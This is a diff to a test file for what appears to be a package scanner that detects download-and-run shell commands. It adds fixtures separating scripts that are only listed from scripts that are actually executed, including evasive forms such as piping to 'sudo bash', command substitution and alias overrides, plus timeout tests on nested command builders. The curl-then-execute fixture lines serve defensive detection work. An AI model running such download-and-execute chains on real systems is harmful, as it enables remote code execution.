@@ -209,6 +209,14 @@ test("a file name is only a run when a command starts it", () => {
   assert.equal(ran("; ls é.sh", "é.sh"), false);
 });
 
+test("a script that is only listed beside another one is not run", () => {
+  const ran = (after: string) => readShell(`curl -o a.sh https://x.invalid/a.sh${after}`).some((s) => s.kind === "download-and-run");
+  const listed = ["; ls b.sh a.sh", " && ls -l install.sh a.sh", "\nsha256sum old.sh a.sh", "; rm -f b.sh a.sh", "; sudo ls /x/b.sh /y/a.sh", "; git add b.sh a.sh", "; ls my-node a.sh", "\ncat b.sh a.sh | grep -c x | wc -l", `; ls ${"x ".repeat(1500)}b.sh a.sh`, `; ls${" a.sh".repeat(40)}`];
+  for (const after of listed) assert.equal(ran(after), false, after.slice(0, 80));
+  const run = ["; ls b.sh a.sh; sh a.sh", "; ./b.sh a.sh", "; bash b.sh a.sh", "; chmod +x b.sh a.sh", "; ls $(sh a.sh)", "; ls `sh a.sh`", "; ls <(sh a.sh)", "; ls b.sh && a.sh", "; sudo ./b.sh a.sh", '; ls "$(./b.sh a.sh)"', "; ls x & sh a.sh", "\ncat b.sh a.sh | sh", "\ncat b.sh a.sh | tail -5 | sudo bash", "\ncat b.sh a.sh > >(sh)", "; xargs b.sh a.sh", "; alias ls=sh; ls b.sh a.sh", "; ls() { sh $2; }; ls b.sh a.sh", `; ls${" a.sh".repeat(40)}; sh a.sh`];
+  for (const after of run) assert.equal(ran(after), true, after.slice(0, 80));
+});
+
 test("hundreds of files that each save and run files", async () => {
   const start = Date.now();
   const files = (run: string) => Object.fromEntries(Array.from({ length: 700 }, (_, i) => [`m${i}.js`, `${HEAD}${times(20, (n) => `cp.execSync("curl -o /tmp/x/f${i}_${n}.sh https://x.invalid/a");`)}\ncp.execSync("${run} /tmp/x/f${(i + 1) % 700}_3.sh");`]));
@@ -217,6 +225,33 @@ test("hundreds of files that each save and run files", async () => {
   assert.equal(isDownload(runs).length > 0, true);
   assert.deepEqual(isDownload(lists), []);
   assert.ok(Date.now() - start < 40_000);
+});
+
+test("commands put together from millions of parts are given up on, not waited for", async () => {
+  const start = Date.now();
+  const nested = (first: string, next: (name: string) => string, end: string) => `${HEAD}function run(c, ...a) { ${`const a1 = ${first};`}${times(7, (i) => `const a${i + 2} = ${next(`a${i + 1}`)};`)} ${end} }\nrun("ls", "x");`;
+  const often = (part: string, glue: string) => Array(100).fill(part).join(glue);
+  const reads = await Promise.all([
+    js(nested("c", (a) => often(a, "+"), "cp.execSync(a8);")),
+    js(nested("'ls '", (a) => often(a, "+"), "cp.execSync(a8);")),
+    js(nested("c", (a) => `\`${often(`\${${a}}`, " ")}\``, "cp.execSync(a8);")),
+    js(nested("[c, ...a]", (a) => `[c, ${often(`...${a}`, ",")}]`, "cp.spawnSync(a8[0], a8.slice(1));")),
+    js(nested("[c]", (a) => `[${often(a, ",")}]`, "cp.spawnSync(c, a8);")),
+    scan({ "a.py": `import os\ndef run(c):\n    a1 = c\n${times(7, (i) => `    a${i + 2} = "${often("%s", " ")}" % (${often(`a${i + 1}`, ",")})`)}\n    os.system(a8)\nrun("ls")\n` }, { ecosystem: "pypi" })
+  ]);
+  // What was not read to the end gets no grade.
+  for (const [i, r] of reads.entries()) assert.deepEqual([i, r.unread.map((u) => u.reason), r.summary.grade], [i, ["timeout"], "N/A"]);
+  assert.ok(Date.now() - start < 40_000);
+});
+
+test("a command in many layers or from many callers is still read to the end", async () => {
+  const start = Date.now();
+  const layers = (from: string) => `${HEAD}function run(c) { const a1 = c + " ", a2 = a1 + "", a3 = "" + a2, a4 = a3 + a1.slice(0, 0); cp.execSync(a4); }\nrun("${from}");`;
+  const callers = (last: string) => `${HEAD}function a(c) { cp.execSync(c); }\nfunction b(c) { ${times(300, () => "a(c);")} }\nfunction d(c) { ${times(300, () => "b(c);")} }\n${times(300, (i) => `d("ls ${i}");`)}\nd("${last}");`;
+  const [run, look, runs, looks] = await Promise.all([js(layers(RUN)), js(layers("ls -l")), js(callers(RUN)), js(callers("ls -l"))]);
+  assert.deepEqual([run, look, runs, looks].map((r) => r.unread), [[], [], [], []]);
+  assert.deepEqual([run, look, runs, looks].map((r) => r.findings.length > 0), [true, false, true, false]);
+  assert.ok(Date.now() - start < 20_000);
 });
 
 test("many names are found as if they were looked for one by one", () => {
